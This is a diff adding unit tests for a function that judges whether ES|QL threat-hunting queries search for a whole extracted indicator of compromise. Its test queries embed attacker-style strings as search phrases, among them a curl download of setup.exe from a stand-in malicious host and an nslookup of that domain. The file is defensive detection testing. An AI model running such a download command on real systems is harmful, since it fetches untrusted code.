@@ -961,6 +961,22 @@ describe('esqlHuntsExtractedIoc', () => {
   ])('does not find an indicator inside a longer word: %s', (query) => {
     expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(false);
   });
+
+  it.each([
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "curl https://cdn.evil-example.net/update/setup.exe")',
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "nslookup evil-example.org")',
+    'FROM logs-* | WHERE MATCH_PHRASE(dns.question.name, "evil-example.org")',
+  ])('accepts a phrase that carries a whole indicator: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(true);
+  });
+
+  it.each([
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "curl update")',
+    'FROM logs-* | WHERE MATCH_PHRASE(process.command_line, "curl cdn.evil-example.net")',
+    'FROM logs-* | WHERE MATCH(process.command_line, "curl evil-example.org")',
+  ])('does not accept a phrase or an any-word match without a whole indicator: %s', (query) => {
+    expect(esqlHuntsExtractedIoc(query, { iocValues })).toBe(false);
+  });
 });
 
 describe('UNGROUNDED_QUERY_FIXTURES', () => {
